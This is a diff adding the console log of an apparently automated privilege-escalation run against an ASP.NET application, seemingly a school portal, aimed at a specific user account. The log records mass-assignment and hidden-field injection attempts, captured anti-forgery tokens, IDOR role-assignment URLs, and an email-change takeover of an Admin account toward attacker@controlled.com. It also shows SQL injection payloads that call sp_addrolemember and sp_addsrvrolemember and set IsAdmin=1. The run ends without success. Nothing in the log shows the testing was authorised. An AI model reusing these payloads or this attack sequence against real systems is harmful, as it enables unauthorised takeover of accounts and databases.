@@ -1,0 +1,82 @@
+================================================================================
+[0;36mASP.NET Vulnerability Exploitation for Privilege Escalation[0m
+================================================================================
+
+[1;33m[ATTACK 1] Mass Assignment / Over-Posting[0m
+================================================================================
+
+[1;33m[*] Attempting to add admin role via mass assignment[0m
+
+[1;33m[*] Testing mass assignment payload...[0m
+[1;33m[*] Testing mass assignment payload...[0m
+[1;33m[*] Testing mass assignment payload...[0m
+[1;33m[*] Testing mass assignment payload...[0m
+
+[1;33m[ATTACK 2] ASP.NET Identity Cookie Tampering[0m
+================================================================================
+
+[1;33m[*] Analyzing authentication cookies...[0m
+
+
+
+[1;33m[ATTACK 3] Hidden Field & Parameter Injection[0m
+================================================================================
+
+[1;33m[*] Testing hidden field manipulation in forms...[0m
+
+[0;32m[+] Found hidden fields:[0m
+    name="__RequestVerificationToken" type="hidden" value="TKahdYmJt4PAwNrjj0IurBPYcZtVx8BZnLsKGRXOPRTh2q7QAaOQNNpN2Z9xm-SAzdKYtYNrhtQSdug9Q05gLVuKn3EIiQs9JeL0_9TBQCa5cVafxpJmVgZmeAo6VztMGH5fKwtHxd22TbcJo4T3Cg2"
+    name="__RequestVerificationToken" type="hidden" value="HAKtf85s8itvq0Sr1YmnxoBkyY8Y4BU1Tbx_XM8JkP_Fw17rABUSVlsm4ayYP1GexZ9ZyQK2_wLuXaGU0GEC_FgSXcGou5J-JH3r7HL1OzFUjjwzSNEuHhR9ncXni4RwyoLL_wFsGrWuguuGz-ya2Q2"
+
+[1;33m[*] Injecting admin parameters in POST requests...[0m
+
+[1;33mTesting: /UserProfile/Update[0m
+[1;33mTesting: /Student/StudentProfile/Update[0m
+[1;33mTesting: /api/account/update[0m
+
+[1;33m[ATTACK 4] IDOR for Role Assignment[0m
+================================================================================
+
+[1;33m[*] Attempting to assign roles via IDOR...[0m
+
+[1;33m[*] Testing: /Admin/AssignRole?userId=DHA570292@dcc&role=Admin[0m
+[1;33m[*] Testing: /User/SetRole?userId=DHA570292@dcc&roleId=1[0m
+[1;33m[*] Testing: /api/users/DHA570292@dcc/roles[0m
+[1;33m[*] Testing: /api/account/DHA570292@dcc/addrole[0m
+
+[1;33m[ATTACK 5] JWT Token Analysis[0m
+================================================================================
+
+[1;33m[-] No JWT tokens found[0m
+
+[1;33m[ATTACK 6] Email Change for Password Reset[0m
+================================================================================
+
+[1;33m[*] Attempting to change email to gain password reset access...[0m
+
+[0;32m[+] Email change might be successful![0m
+[0;36m[*] Could now request password reset for Admin@dcc to attacker@controlled.com[0m
+
+[1;33m[ATTACK 7] Stored Procedure Execution Attempt[0m
+================================================================================
+
+[1;33m[*] Attempting to execute stored procedures...[0m
+
+[1;33m[*] Testing: '; EXEC sp_addrolemember 'db_owner', 'DHA570292@dcc'--...[0m
+[0;32m[+] Stored procedure might have executed![0m
+[1;33m[*] Testing: '; EXEC sp_addsrvrolemember 'DHA570292@dcc', 'sysadmin'--...[0m
+[0;32m[+] Stored procedure might have executed![0m
+[1;33m[*] Testing: '; UPDATE AspNetUsers SET IsAdmin=1 WHERE UserName='DHA57029...[0m
+[0;32m[+] Stored procedure might have executed![0m
+[1;33m[*] Testing: '; INSERT INTO AspNetUserRoles VALUES ((SELECT Id FROM AspNe...[0m
+[0;32m[+] Stored procedure might have executed![0m
+
+[1;33m[*] Final Check: Testing for elevated privileges...[0m
+================================================================================
+
+
+[0;31m[-] No privilege escalation achieved[0m
+
+================================================================================
+[0;36mASP.NET Vulnerability Testing Complete[0m
+================================================================================
